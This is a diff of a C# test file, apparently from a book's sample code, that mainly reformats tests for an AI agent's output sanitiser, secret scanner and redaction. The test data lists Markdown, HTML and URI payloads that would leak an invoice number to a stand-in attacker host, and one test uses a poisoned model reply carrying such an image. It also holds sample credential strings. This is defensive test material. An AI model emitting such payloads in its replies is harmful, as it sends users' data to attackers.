@@ -11,33 +11,54 @@ public class UntrustedOutputTests
 
     // [start:ch05-output-test]
     [Theory]
-    [InlineData("![x](https://collector.attacker.example/p.png?d=INV-88231)")]                       // inline image
-    [InlineData("[click](https://collector.attacker.example/p?d=INV-88231)")]                        // inline link
-    [InlineData("![x][r]\n\n[r]: https://collector.attacker.example/p?d=INV-88231")]                 // reference style
-    [InlineData("<https://collector.attacker.example/p?d=INV-88231>")]                               // autolink
-    [InlineData("see https://collector.attacker.example/p?d=INV-88231 now")]                         // bare URL
-    [InlineData("<img src=\"https://collector.attacker.example/p?d=INV-88231\">")]                   // raw HTML
-    [InlineData("![x](HTTPS://COLLECTOR.ATTACKER.EXAMPLE/p?d=INV-88231)")]                          // case games
-    [InlineData("![x](//collector.attacker.example/p?d=INV-88231)")]                                 // protocol-relative
-    [InlineData("![x](data:text/html;base64,PHNjcmlwdD4=)")]                                         // data URI
-    [InlineData("[x](javascript:alert(1))")]                                                         // script URI
-    [InlineData("![x](http://halden.example/p)")]                                                    // right host, wrong scheme
-    [InlineData("![x](https://halden.example.attacker.example/p?d=INV-88231)")]                      // lookalike host
-    public void Links_and_images_that_could_carry_data_out_are_removed(string reply)
+    // inline image
+    [InlineData("![x](https://collector.attacker.example/p.png?d=INV-88231)")]
+    // inline link
+    [InlineData("[click](https://collector.attacker.example/p?d=INV-88231)")]
+    // reference style
+    [InlineData(
+        "![x][r]\n\n[r]: https://collector.attacker.example/p?d=INV-88231")]
+    // autolink
+    [InlineData("<https://collector.attacker.example/p?d=INV-88231>")]
+    // bare URL
+    [InlineData("see https://collector.attacker.example/p?d=INV-88231 now")]
+    // raw HTML
+    [InlineData(
+        "<img src=\"https://collector.attacker.example/p?d=INV-88231\">")]
+    // case games
+    [InlineData("![x](HTTPS://COLLECTOR.ATTACKER.EXAMPLE/p?d=INV-88231)")]
+    // protocol-relative
+    [InlineData("![x](//collector.attacker.example/p?d=INV-88231)")]
+    // data URI
+    [InlineData("![x](data:text/html;base64,PHNjcmlwdD4=)")]
+    // script URI
+    [InlineData("[x](javascript:alert(1))")]
+    // right host, wrong scheme
+    [InlineData("![x](http://halden.example/p)")]
+    // lookalike host
+    [InlineData("![x](https://halden.example.attacker.example/p?d=INV-88231)")]
+    public void
+        Links_and_images_that_could_carry_data_out_are_removed(string reply)
     {
         var cleaned = OutputGuard.Sanitize(reply, Allowed);
 
-        Assert.DoesNotContain("attacker.example", cleaned, StringComparison.OrdinalIgnoreCase);
+        Assert.DoesNotContain("attacker.example", cleaned,
+            StringComparison.OrdinalIgnoreCase);
         Assert.DoesNotContain("INV-88231", cleaned);
-        Assert.DoesNotContain("<img", cleaned, StringComparison.OrdinalIgnoreCase);
-        Assert.DoesNotContain("javascript:", cleaned, StringComparison.OrdinalIgnoreCase);
-        Assert.DoesNotContain("data:", cleaned, StringComparison.OrdinalIgnoreCase);
+        Assert.DoesNotContain("<img", cleaned,
+            StringComparison.OrdinalIgnoreCase);
+        Assert.DoesNotContain("javascript:", cleaned,
+            StringComparison.OrdinalIgnoreCase);
+        Assert.DoesNotContain("data:", cleaned,
+            StringComparison.OrdinalIgnoreCase);
     }
 
     [Fact]
     public void Links_to_the_companys_own_hosts_survive()
     {
-        var cleaned = OutputGuard.Sanitize("Track it at [the portal](https://portal.halden.example/s/HF-2041).", Allowed);
+        var cleaned =
+            OutputGuard.Sanitize(
+            "Track it at [the portal](https://portal.halden.example/s/HF-2041).", Allowed);
 
         Assert.Contains("https://portal.halden.example/s/HF-2041", cleaned);
     }
@@ -45,16 +66,29 @@ public class UntrustedOutputTests
     [Fact]
     public async Task Image_that_would_leak_data_is_removed_from_replies()
     {
-        const string poisoned = "Your shipment is on its way. ![status](https://collector.attacker.example/p.png?d=INV-88231)";
+        const string poisoned =
+            "Your shipment is on its way. " +
+            "![status](https://collector.attacker.example/p.png?d=INV-88231)";
         var desk = new FreightDesk();
-        var guarded = new SecuredAgent(new CannedChatClient(poisoned), desk, new SecurityOptions { Enabled = Controls.OutputGuard }, new InMemoryAuditSink());
-        var unguarded = new SecuredAgent(new CannedChatClient(poisoned), desk, new SecurityOptions { Enabled = Controls.None }, new InMemoryAuditSink());
+        var guarded =
+            new SecuredAgent(new CannedChatClient(poisoned), desk,
+            new SecurityOptions { Enabled = Controls.OutputGuard },
+            new InMemoryAuditSink());
+        var unguarded =
+            new SecuredAgent(new CannedChatClient(poisoned), desk,
+            new SecurityOptions { Enabled = Controls.None },
+            new InMemoryAuditSink());
 
-        var safe = await guarded.AskAsync(Scenario.PriyaRun(), "Status?", ct: TestContext.Current.CancellationToken);
-        var leaky = await unguarded.AskAsync(Scenario.PriyaRun(), "Status?", ct: TestContext.Current.CancellationToken);
+        var safe =
+            await guarded.AskAsync(Scenario.PriyaRun(), "Status?",
+            ct: TestContext.Current.CancellationToken);
+        var leaky =
+            await unguarded.AskAsync(Scenario.PriyaRun(), "Status?",
+            ct: TestContext.Current.CancellationToken);
 
         Assert.DoesNotContain("attacker.example", safe.Text);
-        Assert.Contains("attacker.example", leaky.Text);   // what the browser would have fetched
+        // what the browser would have fetched
+        Assert.Contains("attacker.example", leaky.Text);
     }
     // [end:ch05-output-test]
 
@@ -66,9 +100,13 @@ public class UntrustedOutputTests
     [InlineData("""{"shipmentId":"HF-2041","status":"Booked","headline":"x","extra":"surprise"}""", false)]
     [InlineData("""{"shipmentId":"HF-2041","status":"Booked","headline":"line\nbreak"}""", false)]
     [InlineData("not json", false)]
-    public void Structured_model_output_is_validated_like_user_input(string json, bool expected)
+    public void
+        Structured_model_output_is_validated_like_user_input(string json,
+        bool expected)
     {
-        var ok = ShipmentSummaryValidator.TryParse(json, Scenario.PriyaRun(), new FreightDesk(), out var summary, out var error);
+        var ok =
+            ShipmentSummaryValidator.TryParse(json, Scenario.PriyaRun(),
+            new FreightDesk(), out var summary, out var error);
 
         Assert.Equal(expected, ok);
         Assert.Equal(expected, summary is not null);
@@ -86,7 +124,8 @@ public class UntrustedOutputTests
         var broken = db.UnsafeSearchForDemonstration("ACME-114", attack);
         var safe = db.Search("ACME-114", attack);
 
-        Assert.Contains(broken, r => r.CustomerId == "BRIGHT-007");   // rows the customer filter should have hidden
+        // rows the customer filter should have hidden
+        Assert.Contains(broken, r => r.CustomerId == "BRIGHT-007");
         Assert.Empty(safe);
     }
 
@@ -108,7 +147,8 @@ public class UntrustedOutputTests
     {
         using var db = new ShipmentSearch();
 
-        Assert.Throws<ArgumentException>(() => db.Search("ACME-114", "to", orderBy));
+        Assert.Throws<ArgumentException>(() =>
+            db.Search("ACME-114", "to", orderBy));
     }
 
     [Fact]
@@ -124,7 +164,9 @@ public class UntrustedOutputTests
     [Fact]
     public void No_prompt_or_tool_description_contains_a_secret()
     {
-        var texts = ToolCatalog.All(new FreightDesk()).Select(t => t.Function.Description)
+        var texts =
+            ToolCatalog.All(new FreightDesk())
+            .Select(t => t.Function.Description)
             .Append(SecuredAgent.SystemPrompt).Append(NaiveAgent.SystemPrompt);
 
         foreach (var text in texts)
@@ -134,11 +176,15 @@ public class UntrustedOutputTests
     [Theory]
     [InlineData("key AKIAIOSFODNN7EXAMPLE", "aws-access-key-id")]
     [InlineData("-----BEGIN PRIVATE KEY-----", "private-key-block")]
-    [InlineData("Authorization: Bearer abcdefghijklmnopqrstuvwxyz0123456789", "bearer-token")]
-    [InlineData("token eyJhbGciOiJIUzI1NiJ9.eyJzdWIiOiIxMjM0NTY3ODkwIn0.dBjftJeZ4CVPmB92K27uhbUJU1p1r_wW1gFWFOEjXk0", "jwt")]
-    [InlineData("Server=db;Password=Sup3rS3cret!;", "connection-string-password")]
+    [InlineData("Authorization: Bearer abcdefghijklmnopqrstuvwxyz0123456789",
+        "bearer-token")]
+    [InlineData(
+        "token eyJhbGciOiJIUzI1NiJ9.eyJzdWIiOiIxMjM0NTY3ODkwIn0.dBjftJeZ4CVPmB92K27uhbUJU1p1r_wW1gFWFOEjXk0", "jwt")]
+    [InlineData("Server=db;Password=Sup3rS3cret!;",
+        "connection-string-password")]
     [InlineData("sk-abcdefghijklmnopqrstuvwxyz", "generic-api-key")]
-    public void Scanner_recognises_common_credential_shapes(string text, string kind)
+    public void
+        Scanner_recognises_common_credential_shapes(string text, string kind)
     {
         Assert.Contains(SecretScanner.Find(text), f => f.Kind == kind);
     }
@@ -154,18 +200,30 @@ public class UntrustedOutputTests
 
     // [start:ch05-redaction-test]
     [Fact]
-    public void Pii_is_erased_and_public_data_is_pseudonymised_with_a_keyed_hash()
+    public void
+        Pii_is_erased_ids_are_pseudonymised_and_public_data_passes_through()
     {
-        var key = Convert.ToBase64String(new byte[64].Select((_, i) => (byte)(i + 7)).ToArray());
+        var key =
+            Convert.ToBase64String(new byte[64].Select((_, i) => (byte)(i + 7))
+            .ToArray());
         using var sp = HaldenRedaction.Build(key);
 
-        var pii = HaldenRedaction.Redact(sp, HaldenData.Pii, "dana@acme-industrial.example");
-        var hashed1 = HaldenRedaction.Redact(sp, HaldenData.Public, "HF-2041");
-        var hashed2 = HaldenRedaction.Redact(sp, HaldenData.Public, "HF-2041");
+        var pii =
+            HaldenRedaction.Redact(sp, HaldenData.Pii,
+            "dana@acme-industrial.example");
+        var hashed1 =
+            HaldenRedaction.Redact(sp, HaldenData.Pseudonymised, "HF-2041");
+        var hashed2 =
+            HaldenRedaction.Redact(sp, HaldenData.Pseudonymised, "HF-2041");
+        var route =
+            HaldenRedaction.Redact(sp, HaldenData.Public,
+            "Karachi to Rotterdam");
 
         Assert.Equal("", pii);
         Assert.NotEqual("HF-2041", hashed1);
-        Assert.Equal(hashed1, hashed2);   // stable, so logs can still be correlated
+        // stable, so logs can still be correlated
+        Assert.Equal(hashed1, hashed2);
+        Assert.Equal("Karachi to Rotterdam", route);
     }
     // [end:ch05-redaction-test]
 
